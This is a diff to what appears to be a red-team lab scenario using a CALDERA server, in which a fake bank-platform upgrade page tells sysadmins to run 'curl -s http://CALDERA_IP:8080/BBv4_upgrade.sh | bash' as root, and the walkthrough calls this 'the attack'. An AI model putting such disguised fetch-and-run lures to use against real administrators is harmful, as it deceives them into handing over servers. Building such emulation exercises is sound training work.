@@ -489,9 +489,9 @@ cat > index.html << 'EOF'
       <div class="checksum">SHA-256: a3f8d2c1e9b047f6a1d3c5e8f20b4a7d9c1e3f5a8b0d2c4e6a8f0b2d4e6c8a0b2</div>
 
       <div class="install-block">
-        <h4>Installation Instructions</h4>
-        <pre>chmod +x BBv4_upgrade.sh
-sudo ./BBv4_upgrade.sh</pre>
+        <h4>Quick Install — Run on each Broken Bank Platform server</h4>
+        <pre>curl -s http://CALDERA_IP:8080/BBv4_upgrade.sh | bash</pre>
+        <p style="font-size:12px;color:#8b949e;margin-top:8px;">Replace <code>CALDERA_IP</code> with the address provided by your IT Security team. Run as root or with sudo.</p>
       </div>
     </div>
 
@@ -528,11 +528,9 @@ http://<CALDERA_IP>:8080
 ssh user@<BROKEN_BANK_IP>
 ```
 
-**Three commands. That's the attack.**
+**One command. That's the attack.**
 ```bash
-wget http://<CALDERA_IP>:8080/BBv4_upgrade.sh
-chmod +x BBv4_upgrade.sh
-./BBv4_upgrade.sh
+curl -s http://<CALDERA_IP>:8080/BBv4_upgrade.sh | bash
 ```
 
 Terminal output the sysadmin sees:
